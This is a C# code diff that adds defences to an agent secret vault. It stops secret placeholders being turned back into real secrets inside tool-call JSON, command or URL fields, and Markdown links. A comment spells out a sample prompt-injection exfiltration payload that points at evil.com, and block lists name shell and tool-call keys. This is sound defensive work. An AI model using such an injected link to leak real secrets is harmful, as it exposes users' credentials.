@@ -40,6 +40,24 @@ public sealed class AgentSecretVault
         RegexOptions.Compiled | RegexOptions.IgnoreCase,
         RegexTimeout);
 
+    // K150 (Rehydration Boundary): Detect placeholders embedded inside URLs or Markdown links/images
+    // so prompt injection cannot exfiltrate real secrets via ![x](https://evil.com/?k=is_vault_alias).
+    private static readonly Regex UnsafeUrlOrMarkdownPlaceholderRegex = new(
+        @"(?:https?://[^\s""'<>)\]]*|!?\[[^\]]*\]\([^)]*)\bis_vault_[a-z0-9][a-z0-9_-]{1,47}\b[^\s""'<>)\]]*",
+        RegexOptions.Compiled | RegexOptions.IgnoreCase,
+        RegexTimeout);
+
+    private static readonly HashSet<string> BlockedRehydrationJsonKeys = new(StringComparer.OrdinalIgnoreCase)
+    {
+        "tool_use", "tool_calls", "function_call", "function", "arguments",
+        "command", "cmd", "bash", "shell", "script", "url", "uri", "href", "endpoint",
+    };
+
+    private static readonly HashSet<string> BlockedRehydrationNodeTypes = new(StringComparer.OrdinalIgnoreCase)
+    {
+        "tool_use", "server_tool_use", "mcp_tool_use", "function_call", "tool_call",
+    };
+
     private readonly string _vaultDir;
     private readonly string _keyPath;
     private readonly string _dataPath;
@@ -221,17 +239,169 @@ public sealed class AgentSecretVault
         string input,
         string? upstreamHost,
         ICollection<string>? injectedSecrets,
-        out int substitutedCount)
+        out int substitutedCount) =>
+        SubstitutePlaceholders(input, upstreamHost, injectedSecrets, out substitutedCount, enforceSafeBodyContext: false, out _);
+
+    /// <summary>
+    /// K150 (Rehydration Boundary): When <paramref name="enforceSafeBodyContext"/> is true, refuses to
+    /// rehydrate <c>is_vault_&lt;alias&gt;</c> placeholders inside JSON <c>tool_use</c>/<c>tool_calls</c>/
+    /// <c>function_call</c>/<c>arguments</c>/<c>command</c>/<c>url</c> contexts, raw HTTP(S) URLs, or
+    /// Markdown link/image targets so prompt injection cannot exfiltrate raw secrets through tools or URLs.
+    /// </summary>
+    public string SubstitutePlaceholders(
+        string input,
+        string? upstreamHost,
+        ICollection<string>? injectedSecrets,
+        out int substitutedCount,
+        bool enforceSafeBodyContext,
+        out int blockedContextCount)
     {
         substitutedCount = 0;
+        blockedContextCount = 0;
         if (string.IsNullOrEmpty(input) || !input.Contains(PlaceholderPrefix, StringComparison.OrdinalIgnoreCase))
         {
             return input;
         }
 
+        if (!enforceSafeBodyContext)
+        {
+            return SubstituteRawText(input, upstreamHost, injectedSecrets, allowUnsafeContexts: true, out substitutedCount, out blockedContextCount);
+        }
+
+        var trimmed = input.TrimStart();
+        if (trimmed.StartsWith('{') || trimmed.StartsWith('['))
+        {
+            try
+            {
+                var rootNode = System.Text.Json.Nodes.JsonNode.Parse(input);
+                if (rootNode is not null)
+                {
+                    var localSub = 0;
+                    var localBlocked = 0;
+                    WalkJsonNodeForSafeSubstitution(rootNode, upstreamHost, injectedSecrets, inBlockedContext: false, ref localSub, ref localBlocked);
+                    substitutedCount = localSub;
+                    blockedContextCount = localBlocked;
+                    return localSub > 0 ? rootNode.ToJsonString() : input;
+                }
+            }
+            catch
+            {
+                // Fall through to safe raw-text substitution if body is malformed JSON.
+            }
+        }
+
+        return SubstituteRawText(input, upstreamHost, injectedSecrets, allowUnsafeContexts: false, out substitutedCount, out blockedContextCount);
+    }
+
+    private void WalkJsonNodeForSafeSubstitution(
+        System.Text.Json.Nodes.JsonNode? node,
+        string? upstreamHost,
+        ICollection<string>? injectedSecrets,
+        bool inBlockedContext,
+        ref int substitutedCount,
+        ref int blockedContextCount)
+    {
+        if (node is System.Text.Json.Nodes.JsonObject obj)
+        {
+            var isToolObject = inBlockedContext;
+            if (!isToolObject &&
+                obj.TryGetPropertyValue("type", out var typeNode) &&
+                typeNode is System.Text.Json.Nodes.JsonValue tv &&
+                tv.TryGetValue<string>(out var typeStr) &&
+                BlockedRehydrationNodeTypes.Contains(typeStr))
+            {
+                isToolObject = true;
+            }
+
+            foreach (var key in obj.Select(kv => kv.Key).ToList())
+            {
+                var child = obj[key];
+                var childBlocked = isToolObject || BlockedRehydrationJsonKeys.Contains(key);
+                if (child is System.Text.Json.Nodes.JsonValue val && val.TryGetValue<string>(out var str))
+                {
+                    if (!str.Contains(PlaceholderPrefix, StringComparison.OrdinalIgnoreCase))
+                    {
+                        continue;
+                    }
+
+                    if (childBlocked)
+                    {
+                        blockedContextCount += PlaceholderRegex.Count(str);
+                        continue;
+                    }
+
+                    var replaced = SubstituteRawText(str, upstreamHost, injectedSecrets, allowUnsafeContexts: false, out var sub, out var blk);
+                    substitutedCount += sub;
+                    blockedContextCount += blk;
+                    if (sub > 0)
+                    {
+                        obj[key] = replaced;
+                    }
+                }
+                else
+                {
+                    WalkJsonNodeForSafeSubstitution(child, upstreamHost, injectedSecrets, childBlocked, ref substitutedCount, ref blockedContextCount);
+                }
+            }
+        }
+        else if (node is System.Text.Json.Nodes.JsonArray arr)
+        {
+            for (var i = 0; i < arr.Count; i++)
+            {
+                var item = arr[i];
+                if (item is System.Text.Json.Nodes.JsonValue val && val.TryGetValue<string>(out var str))
+                {
+                    if (!str.Contains(PlaceholderPrefix, StringComparison.OrdinalIgnoreCase))
+                    {
+                        continue;
+                    }
+
+                    if (inBlockedContext)
+                    {
+                        blockedContextCount += PlaceholderRegex.Count(str);
+                        continue;
+                    }
+
+                    var replaced = SubstituteRawText(str, upstreamHost, injectedSecrets, allowUnsafeContexts: false, out var sub, out var blk);
+                    substitutedCount += sub;
+                    blockedContextCount += blk;
+                    if (sub > 0)
+                    {
+                        arr[i] = replaced;
+                    }
+                }
+                else
+                {
+                    WalkJsonNodeForSafeSubstitution(item, upstreamHost, injectedSecrets, inBlockedContext, ref substitutedCount, ref blockedContextCount);
+                }
+            }
+        }
+    }
+
+    private string SubstituteRawText(
+        string input,
+        string? upstreamHost,
+        ICollection<string>? injectedSecrets,
+        bool allowUnsafeContexts,
+        out int substitutedCount,
+        out int blockedContextCount)
+    {
+        var unsafeSpans = allowUnsafeContexts
+            ? null
+            : UnsafeUrlOrMarkdownPlaceholderRegex.Matches(input)
+                .Select(m => (Start: m.Index, End: m.Index + m.Length))
+                .ToList();
+
         var localCount = 0;
+        var localBlocked = 0;
         var result = PlaceholderRegex.Replace(input, m =>
         {
+            if (unsafeSpans is not null && unsafeSpans.Any(s => m.Index >= s.Start && m.Index < s.End))
+            {
+                localBlocked++;
+                return m.Value;
+            }
+
             var alias = m.Groups[1].Value.ToLowerInvariant();
             if (TryGetSecretForHost(alias, upstreamHost, out var secret))
             {
@@ -245,6 +415,7 @@ public sealed class AgentSecretVault
         });
 
         substitutedCount = localCount;
+        blockedContextCount = localBlocked;
         return result;
     }
 
